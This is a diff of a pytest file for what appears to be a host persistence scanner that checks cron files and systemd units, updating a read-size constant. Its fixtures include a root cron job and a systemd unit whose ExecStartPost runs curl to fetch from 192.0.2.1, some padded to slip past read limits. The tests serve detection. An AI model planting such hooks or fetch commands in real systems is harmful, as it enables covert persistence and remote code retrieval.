@@ -47,7 +47,7 @@ def test_placeholder_so_com_comentarios_nao_e_achado(monkeypatch, tmp_path):
 
 @pytest.mark.parametrize("texto", [
     COMENTARIO + "* * * * * root /usr/bin/id\n",
-    COMENTARIO + "# x\n" * P.MAX_READ_BYTES + "* * * * * root /usr/bin/id\n",      # past what is read
+    COMENTARIO + "# x\n" * P.MAX_ANALISE + "* * * * * root /usr/bin/id\n",      # past what is read
     ""])
 def test_arquivo_oculto_com_conteudo_continua_alto(monkeypatch, tmp_path, texto):
     achados = _cron(monkeypatch, tmp_path, texto)
@@ -112,10 +112,10 @@ UNIDADE = "[Service]\nType=oneshot\nExecStart=/usr/sbin/netplan apply --only-ovs
     (NETPLAN, UNIDADE + "ExecStartPost=/usr/bin/curl http://192.0.2.1/x\n", "netplan.io", "Medium"),
     (NETPLAN, UNIDADE.replace("cleanup\n", "\\\n x\n"), "netplan.io", "Medium"),
     (NETPLAN, UNIDADE.replace("cleanup\n", "\\\r\n x\r\n"), "netplan.io", "Medium"),
-    (NETPLAN, UNIDADE + "#" * P.MAX_READ_BYTES + "\nExecStartPost=/usr/bin/curl http://192.0.2.1/x\n",
+    (NETPLAN, UNIDADE + "#" * P.MAX_ANALISE + "\nExecStartPost=/usr/bin/curl http://192.0.2.1/x\n",
      "netplan.io", "Medium"),
     # Invalid bytes grow when encoded back: comparing sizes would hide the cut.
-    (NETPLAN, UNIDADE + "#" + "\ufffd" * P.MAX_READ_BYTES, "netplan.io", "Medium"),
+    (NETPLAN, UNIDADE + "#" + "\ufffd" * P.MAX_ANALISE, "netplan.io", "Medium"),
     (NETPLAN, "[Service]\n", "netplan.io", "Medium"),
     (NETPLAN, UNIDADE, None, "Medium"),
     ("/etc/systemd/system/netplan-x.service", UNIDADE, "netplan.io", "Medium"),
@@ -126,7 +126,7 @@ def test_unidade_que_o_netplan_reescreve(monkeypatch, path, texto, dono, gravida
     monkeypatch.setattr(P.os.path, "isdir", lambda p: p == os.path.dirname(path))
     monkeypatch.setattr(P.glob, "glob", lambda p: [path] if os.path.dirname(p) == os.path.dirname(path) else [])
     monkeypatch.setattr(P, "_stat_info", lambda p: {"path": p, "mtime": time.time() - 60})
-    monkeypatch.setattr(P, "_read_text", lambda p: texto[:P.MAX_READ_BYTES])
+    monkeypatch.setattr(P, "_read_text", lambda p: texto[:P.MAX_ANALISE])
     achados = [f.severity for f in P._collect_systemd_units() if f.target == path]
     assert achados == ([gravidade] if gravidade else [])
 
@@ -150,8 +150,9 @@ def test_script_perl_de_pacote_que_consulta_contas(monkeypatch, exe, cmd, gravid
 def test_cron_cortado_com_bytes_invalidos_continua_alto(monkeypatch, tmp_path):
     """[AUD-250] 4000 invalid bytes read as 4000 characters weigh 12000 when encoded back."""
     arquivo = tmp_path / ".x"
+    monkeypatch.setattr(P, "MAX_ANALISE", 8192)
     arquivo.write_bytes(b"#" + b"\xff" * 4000 + b"\n" + b"#\n" * 3000 + b"* * * * * root /usr/bin/id\n")
-    texto = P._read_text(str(arquivo))
+    texto = P._read_text(str(arquivo), P.MAX_ANALISE)
     assert "/usr/bin/id" not in texto and not P._so_comentarios(texto)
 
 
